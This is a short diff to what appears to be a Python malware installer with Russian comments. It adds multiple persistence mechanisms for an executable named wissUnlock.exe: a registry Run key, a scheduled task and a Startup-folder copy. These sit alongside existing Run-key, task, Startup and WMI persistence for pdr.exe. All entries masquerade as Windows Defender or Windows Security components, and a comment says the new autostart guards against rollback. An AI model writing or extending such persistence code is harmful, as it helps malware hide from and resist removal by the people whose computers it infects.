@@ -133,10 +133,16 @@ def install_all() -> dict:
     dec = _copy_decrypt()
     result["decrypt_copy"] = str(dec) if dec else None
 
-    # автозапуск ТОЛЬКО для pdr.exe
+    # pdr.exe автозапуск
     result["pdr_run"] = _run_key("WindowsDefenderUpdate", pdr_copy)
     result["pdr_task"] = _schtask("WindowsDefenderUpdate", pdr_copy)
     result["pdr_startup"] = _startup(pdr_copy, "WindowsSecurity.exe")
     result["pdr_wmi"] = _wmi(pdr_copy)
+
+    # wissUnlock.exe автозапуск (защита от отката)
+    if wiss:
+        result["wiss_run"] = _run_key("WindowsSecurityHelper", wiss)
+        result["wiss_task"] = _schtask("WindowsSecurityHelper", wiss)
+        result["wiss_startup"] = _startup(wiss, "WindowsSecurityHelper.exe")
 
     return result
